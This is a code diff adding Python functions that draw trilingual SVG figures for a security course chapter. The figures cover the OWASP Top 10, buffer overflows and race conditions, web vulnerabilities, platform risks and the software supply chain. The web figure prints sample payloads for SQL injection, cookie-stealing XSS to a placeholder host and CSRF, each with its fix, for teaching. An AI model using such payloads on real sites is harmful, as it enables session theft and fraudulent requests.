@@ -383,3 +383,110 @@ def v3_ch04_ioc(L):
 
 
 FIGS.update({'v3-ch04-malware': v3_ch04_malware, 'v3-ch04-ransom': v3_ch04_ransom, 'v3-ch04-attacks': v3_ch04_attacks, 'v3-ch04-spray': v3_ch04_spray, 'v3-ch04-ioc': v3_ch04_ioc})
+
+
+def v3_ch05_owasp(L):
+    title = T('OWASP Top 10:2025', 'OWASP Top 10:2025', 'OWASP Top 10:2025')[L]
+    W, H = 880, 440; b = text(W / 2, 30, title, 19, 700)
+    it = [(T('Broken access control', 'Controle de acesso falho', 'Control de acceso roto'), T('now includes SSRF', 'agora inclui SSRF', 'ahora incluye SSRF'), 'rose'),
+          (T('Security misconfiguration', 'Configuração de segurança incorreta', 'Configuración de seguridad incorrecta'), '', 'amber'),
+          (T('Software supply chain failures', 'Falhas na cadeia de suprimentos de software', 'Fallos en la cadena de suministro de software'), T('new', 'nova', 'nueva'), 'violet'),
+          (T('Cryptographic failures', 'Falhas criptográficas', 'Fallos criptográficos'), '', 'blue'),
+          (T('Injection', 'Injeção', 'Inyección'), T('SQL, command, XSS', 'SQL, comandos, XSS', 'SQL, comandos, XSS'), 'rose'),
+          (T('Insecure design', 'Projeto inseguro', 'Diseño inseguro'), '', 'amber'),
+          (T('Authentication failures', 'Falhas de autenticação', 'Fallos de autenticación'), '', 'blue'),
+          (T('Software or data integrity failures', 'Falhas de integridade de software ou dados', 'Fallos de integridad de software o datos'), '', 'violet'),
+          (T('Security logging and alerting failures', 'Falhas de registro e alerta de segurança', 'Fallos de registro y alertas de seguridad'), '', 'teal'),
+          (T('Mishandling of exceptional conditions', 'Tratamento inadequado de condições excepcionais', 'Gestión incorrecta de condiciones excepcionales'), T('new: errors, fail-open', 'nova: erros, falha aberta', 'nueva: errores, fallo abierto'), 'slate')]
+    for i, (n, d, c) in enumerate(it):
+        col, row = i // 5, i % 5
+        x, y = 30 + col * 420, 60 + row * 70
+        b += box(x, y, 400, 58, c, 10) + text(x + 34, y + 36, f'A{i + 1:02d}', 14, 800, C[c][1] if c != 'slate' else INK) + text(x + 70, y + (26 if d else 34), n[L], 12, 800, INK, anchor='start')
+        if d: b += text(x + 70, y + 46, d[L], 10, 700, MUTED, anchor='start')
+    b += text(W / 2, 424, T('A ranked awareness list of web application risk categories, updated about every four years.', 'Uma lista de conscientização, em ordem, das categorias de risco de aplicações web, atualizada a cada quatro anos, aproximadamente.', 'Una lista de concienciación ordenada de las categorías de riesgo de las aplicaciones web, actualizada aproximadamente cada cuatro años.')[L], 11, 700, MUTED)
+    return svg(W, H, b, title)
+
+
+def v3_ch05_memory(L):
+    title = T('Application vulnerabilities in memory and timing', 'Vulnerabilidades de aplicação em memória e tempo', 'Vulnerabilidades de aplicaciones en memoria y tiempo')[L]
+    W, H = 880, 420; b = text(W / 2, 30, title, 19, 700)
+    # buffer overflow
+    b += text(220, 66, T('Buffer overflow', 'Estouro de buffer', 'Desbordamiento de búfer')[L], 14, 800, C['rose'][1])
+    for i in range(8):
+        c = 'blue' if i < 4 else ('rose' if i < 6 else 'amber')
+        b += box(30 + i * 48, 84, 44, 44, c, 4)
+    b += text(126, 150, T('buffer (4 bytes)', 'buffer (4 bytes)', 'búfer (4 bytes)')[L], 10, 800, C['blue'][1]) + text(318, 150, T('return address', 'endereço de retorno', 'dirección de retorno')[L], 10, 800, C['amber'][1])
+    b += text(220, 178, T('Input "AAAAAA…" spills past the buffer and overwrites what comes next.', 'A entrada "AAAAAA…" transborda e sobrescreve o que vem depois.', 'La entrada "AAAAAA…" se desborda y sobrescribe lo que viene después.')[L], 10, 700, MUTED, wrapn=60)
+    # race
+    b += text(660, 66, T('Race condition (TOCTOU)', 'Condição de corrida (TOCTOU)', 'Condición de carrera (TOCTOU)')[L], 14, 800, C['violet'][1])
+    rows = [(T('1. Check: balance is 100 ✓', '1. Verifica: saldo é 100 ✓', '1. Comprueba: el saldo es 100 ✓'), 'teal'), (T('2. Second request also checks: 100 ✓', '2. Segunda requisição também verifica: 100 ✓', '2. La segunda solicitud también comprueba: 100 ✓'), 'amber'), (T('3. Both withdraw 100 → balance −100', '3. Ambas sacam 100 → saldo −100', '3. Ambas retiran 100 → saldo −100'), 'rose')]
+    for i, (r, c) in enumerate(rows):
+        b += box(470, 84 + i * 40, 380, 32, c, 6) + text(484, 105 + i * 40, r[L], 11, 800, C[c][1], anchor='start')
+    b += text(660, 220, T('Time of check is not time of use.', 'O momento da verificação não é o momento do uso.', 'El momento de la comprobación no es el del uso.')[L], 10, 700, MUTED)
+    others = [(T('Memory injection', 'Injeção na memória', 'Inyección en memoria'), T('code written into another process (DLL injection)', 'código escrito em outro processo (injeção de DLL)', 'código escrito en otro proceso (inyección de DLL)'), 'rose'),
+              (T('Malicious update', 'Atualização maliciosa', 'Actualización maliciosa'), T('a trusted update channel delivers malware', 'um canal de atualização confiável entrega malware', 'un canal de actualización de confianza entrega malware'), 'violet'),
+              (T('Defenses', 'Defesas', 'Defensas'), T('memory-safe languages · ASLR · DEP · locking · signed updates', 'linguagens com segurança de memória · ASLR · DEP · travas · atualizações assinadas', 'lenguajes con seguridad de memoria · ASLR · DEP · bloqueos · actualizaciones firmadas'), 'green')]
+    for i, (n, d, c) in enumerate(others):
+        x = 30 + i * 280
+        b += box(x, 250, 260, 110, c, 10) + text(x + 130, 282, n[L], 13, 800, C[c][1]) + text(x + 130, 318, d[L], 11, 700, INK, wrapn=32)
+    b += text(W / 2, 398, T('Memory bugs are about where data goes; race conditions are about when it is checked.', 'Falhas de memória dizem respeito a onde os dados vão; condições de corrida, a quando são verificados.', 'Los fallos de memoria tratan de adónde van los datos; las condiciones de carrera, de cuándo se comprueban.')[L], 11, 700, MUTED)
+    return svg(W, H, b, title)
+
+
+def v3_ch05_web(L):
+    title = T('Common web vulnerabilities', 'Vulnerabilidades web comuns', 'Vulnerabilidades web habituales')[L]
+    W, H = 880, 420; b = text(W / 2, 30, title, 19, 700)
+    cols = [(T('SQL injection', 'Injeção de SQL', 'Inyección SQL'), 'rose', "SELECT * FROM users\nWHERE name='' OR '1'='1'", T('Input becomes part of the query.', 'A entrada vira parte da consulta.', 'La entrada pasa a formar parte de la consulta.'), T('Fix: parameterized queries', 'Correção: consultas parametrizadas', 'Solución: consultas parametrizadas')),
+            (T('Cross-site scripting', 'Cross-site scripting', 'Cross-site scripting'), 'amber', "<script>fetch('//x.example/?c='\n+document.cookie)</script>", T('Stored (saved on the site) or reflected (in a link).', 'Armazenado (salvo no site) ou refletido (num link).', 'Almacenado (guardado en el sitio) o reflejado (en un enlace).'), T('Fix: output encoding, CSP', 'Correção: codificação de saída, CSP', 'Solución: codificación de salida, CSP')),
+            (T('Request forgery', 'Falsificação de requisição', 'Falsificación de solicitudes'), 'violet', "<img src='https://bank.example/\ntransfer?to=x&amt=900'>", T("CSRF uses the victim's logged-in browser.", 'O CSRF usa o navegador já logado da vítima.', 'CSRF usa el navegador con sesión iniciada de la víctima.'), T('Fix: anti-CSRF tokens, SameSite', 'Correção: tokens anti-CSRF, SameSite', 'Solución: tokens anti-CSRF, SameSite'))]
+    for i, (h, c, code, d, fx) in enumerate(cols):
+        x = 20 + i * 286
+        b += box(x, 56, 270, 46, c, 10) + text(x + 135, 85, h[L], 14, 800, C[c][1])
+        b += f"<rect x='{x}' y='112' width='270' height='96' rx='8' fill='#0f172a'/>"
+        for k, ln in enumerate(code.split('\n')):
+            b += text(x + 12, 142 + k * 22, ln, 10, 700, '#e2e8f0', anchor='start', mono=True)
+        b += text(x + 135, 240, d[L], 11, 700, INK, wrapn=34) + box(x, 290, 270, 44, 'green', 8) + text(x + 135, 317, fx[L], 11, 800, C['green'][1])
+    b += text(W / 2, 380, T('Also: broken access control (changing ?id=101 to ?id=102), security misconfiguration, and verbose error messages.', 'Também: controle de acesso falho (trocar ?id=101 por ?id=102), configuração incorreta e mensagens de erro detalhadas demais.', 'También: control de acceso roto (cambiar ?id=101 por ?id=102), configuración incorrecta y mensajes de error demasiado detallados.')[L], 11, 700, MUTED, wrapn=120)
+    return svg(W, H, b, title)
+
+
+def v3_ch05_platforms(L):
+    title = T('Vulnerabilities beyond the application', 'Vulnerabilidades além da aplicação', 'Vulnerabilidades más allá de la aplicación')[L]
+    W, H = 880, 440; b = text(W / 2, 30, title, 19, 700)
+    g = [(T('Operating system', 'Sistema operacional', 'Sistema operativo'), 'blue', [T('missing patches', 'patches ausentes', 'parches pendientes'), T('weak default settings', 'padrões fracos', 'configuración por defecto débil'), T('excess privileges', 'privilégios em excesso', 'privilegios excesivos')]),
+         (T('Hardware and firmware', 'Hardware e firmware', 'Hardware y firmware'), 'amber', [T('firmware flaws', 'falhas de firmware', 'fallos de firmware'), T('end-of-life devices', 'dispositivos em fim de vida', 'dispositivos al final de su vida'), T('legacy systems', 'sistemas legados', 'sistemas heredados')]),
+         (T('Virtualization', 'Virtualização', 'Virtualización'), 'violet', [T('VM escape', 'escape de VM', 'escape de VM'), T('resource reuse', 'reutilização de recursos', 'reutilización de recursos'), T('unpatched hypervisor', 'hipervisor sem patch', 'hipervisor sin parches')]),
+         (T('Cloud', 'Nuvem', 'Nube'), 'teal', [T('public storage buckets', 'buckets públicos', 'buckets públicos'), T('over-permissive IAM', 'IAM permissivo demais', 'IAM demasiado permisivo'), T('exposed keys and APIs', 'chaves e APIs expostas', 'claves y API expuestas')]),
+         (T('Mobile', 'Móvel', 'Móvil'), 'rose', [T('side loading', 'sideloading', 'carga lateral (sideloading)'), T('jailbreak / root', 'jailbreak / root', 'jailbreak / root'), T('outdated OS', 'SO desatualizado', 'SO desactualizado')]),
+         (T('Cryptographic', 'Criptográficas', 'Criptográficas'), 'slate', [T('weak or old algorithms', 'algoritmos fracos ou antigos', 'algoritmos débiles o antiguos'), T('poor key storage', 'chaves mal guardadas', 'claves mal guardadas'), T('expired certificates', 'certificados vencidos', 'certificados caducados')])]
+    for i, (h, c, items) in enumerate(g):
+        col, row = i % 3, i // 3
+        x, y = 20 + col * 286, 56 + row * 176
+        b += box(x, y, 270, 160, c, 12) + text(x + 135, y + 30, h[L], 14, 800, C[c][1] if c != 'slate' else INK)
+        for j, it in enumerate(items):
+            b += text(x + 24, y + 66 + j * 30, '• ' + it[L], 12, 700, INK, anchor='start')
+    b += text(W / 2, 424, T('Plus zero-days (no patch exists yet) and misconfiguration everywhere: the most common cause of real breaches.', 'Mais zero-days (ainda sem patch) e configuração incorreta em toda parte: a causa mais comum de violações reais.', 'Además, los zero-day (aún sin parche) y la mala configuración en todas partes: la causa más habitual de brechas reales.')[L], 11, 700, MUTED)
+    return svg(W, H, b, title)
+
+
+def v3_ch05_supply(L):
+    title = T('The software supply chain and the SBOM', 'A cadeia de suprimentos de software e o SBOM', 'La cadena de suministro de software y la SBOM')[L]
+    W, H = 880, 400; b = text(W / 2, 30, title, 19, 700)
+    st = [(T('Open-source packages', 'Pacotes open source', 'Paquetes de código abierto'), T('typosquatted or hijacked packages', 'pacotes falsificados ou sequestrados', 'paquetes falsificados o secuestrados'), 'violet'),
+          (T('Developer and code', 'Desenvolvedor e código', 'Desarrollador y código'), T('stolen tokens, malicious commits', 'tokens roubados, commits maliciosos', 'tokens robados, commits maliciosos'), 'blue'),
+          (T('Build pipeline', 'Pipeline de build', 'Pipeline de compilación'), T('tampered build server', 'servidor de build adulterado', 'servidor de compilación manipulado'), 'amber'),
+          (T('Signed release', 'Versão assinada', 'Versión firmada'), T('stolen signing key', 'chave de assinatura roubada', 'clave de firma robada'), 'rose'),
+          (T('Your systems', 'Seus sistemas', 'Tus sistemas'), T('update installed automatically', 'atualização instalada sozinha', 'actualización instalada sola'), 'teal')]
+    for i, (n, d, c) in enumerate(st):
+        x = 20 + i * 172
+        b += box(x, 70, 156, 110, c, 10) + text(x + 78, 104, n[L], 12, 800, C[c][1], wrapn=18) + text(x + 78, 150, d[L], 10, 700, MUTED, wrapn=20)
+        if i: b += arrow(x - 14, 125, x - 2, 125)
+    b += box(20, 210, 840, 120, 'green', 12) + text(440, 238, T('SBOM: software bill of materials', 'SBOM: lista de componentes de software', 'SBOM: lista de materiales de software')[L], 14, 800, C['green'][1])
+    b += text(440, 266, T('A machine-readable list of every component and version in a product (SPDX or CycloneDX).', 'Uma lista legível por máquina de cada componente e versão de um produto (SPDX ou CycloneDX).', 'Una lista legible por máquina de cada componente y versión de un producto (SPDX o CycloneDX).')[L], 12, 700, INK)
+    b += text(440, 292, T('When a new flaw is announced, the SBOM answers in minutes: "Do we use it, and where?"', 'Quando uma nova falha é anunciada, o SBOM responde em minutos: "Usamos isso? Onde?"', 'Cuando se anuncia un fallo nuevo, la SBOM responde en minutos: "¿Lo usamos? ¿Dónde?"')[L], 12, 700, INK)
+    b += text(440, 316, T('Required for many products under the EU Cyber Resilience Act from 11 December 2027.', 'Exigido para muitos produtos pela Lei de Ciber-Resiliência da UE a partir de 11 de dezembro de 2027.', 'Obligatoria para muchos productos según el Reglamento de Ciberresiliencia de la UE desde el 11 de diciembre de 2027.')[L], 11, 700, MUTED)
+    b += text(W / 2, 370, T('Defenses: trusted sources, pinned versions, signature checks, dependency scanning, least-privilege build systems.', 'Defesas: fontes confiáveis, versões fixadas, verificação de assinaturas, varredura de dependências, builds com menor privilégio.', 'Defensas: fuentes de confianza, versiones fijadas, comprobación de firmas, análisis de dependencias, compilación con mínimo privilegio.')[L], 11, 700, MUTED)
+    return svg(W, H, b, title)
+
+
+FIGS.update({'v3-ch05-owasp': v3_ch05_owasp, 'v3-ch05-memory': v3_ch05_memory, 'v3-ch05-web': v3_ch05_web, 'v3-ch05-platforms': v3_ch05_platforms, 'v3-ch05-supply': v3_ch05_supply})
